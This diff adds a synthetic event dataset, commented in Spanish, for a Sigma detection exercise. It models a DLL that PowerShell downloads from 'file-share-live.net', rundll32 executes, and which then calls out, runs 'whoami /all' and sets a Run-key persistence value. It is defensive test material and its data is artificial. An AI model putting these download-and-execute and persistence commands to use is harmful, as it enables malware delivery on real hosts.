@@ -1,0 +1,88 @@
+# Ataque 025: DLL descargada a Temp ejecutada con rundll32 (spec B6 §7 — sección Práctica Sigma)
+#
+# 🔒 Dataset de la pista Sigma. Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FP se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+- id: ax-025-e01
+  ts: '2026-05-22T16:02:10Z'
+  type: process_creation
+  host: MKT-PC-09
+  user: ACME\s.oyola
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3310
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 3355
+    cmdline: powershell.exe -nop -c "Invoke-WebRequest http://file-share-live.net/inv/invoice.dll -OutFile
+      C:\Users\s.oyola\AppData\Local\Temp\invoice.dll"
+  integrity: Medium
+- id: ax-025-e02
+  ts: '2026-05-22T16:02:14Z'
+  type: file_create
+  host: MKT-PC-09
+  user: ACME\s.oyola
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 3355
+  file:
+    path: C:\Users\s.oyola\AppData\Local\Temp\invoice.dll
+    name: invoice.dll
+  hashes:
+    sha256: 8f2c6a4e1b9d3057f2c6a4e1b9d3057f2c6a4e1b9d3057f2c6a4e1b9d3057f2c
+- id: ax-025-e03
+  ts: '2026-05-22T16:02:18Z'
+  type: process_creation
+  host: MKT-PC-09
+  user: ACME\s.oyola
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3310
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 3402
+    cmdline: rundll32.exe C:\Users\s.oyola\AppData\Local\Temp\invoice.dll,Start
+  integrity: Medium
+- id: ax-025-e04
+  ts: '2026-05-22T16:02:22Z'
+  type: network_connection
+  host: MKT-PC-09
+  user: ACME\s.oyola
+  process:
+    image: C:\Users\s.oyola\AppData\Local\Temp\invoice.dll
+    pid: 3402
+  dst:
+    ip: 185.244.77.91
+    port: 443
+    hostname: file-share-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1668
+- id: ax-025-e05
+  ts: '2026-05-22T16:03:05Z'
+  type: process_creation
+  host: MKT-PC-09
+  user: ACME\s.oyola
+  parent:
+    image: C:\Users\s.oyola\AppData\Local\Temp\invoice.dll
+    pid: 3402
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3466
+    cmdline: cmd.exe /c whoami /all
+  integrity: Medium
+- id: ax-025-e06
+  ts: '2026-05-22T16:03:12Z'
+  type: registry_set
+  host: MKT-PC-09
+  user: ACME\s.oyola
+  process:
+    image: C:\Users\s.oyola\AppData\Local\Temp\invoice.dll
+    pid: 3402
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: InvoiceUpdate
+    data: C:\Users\s.oyola\AppData\Local\Temp\invoice.dll
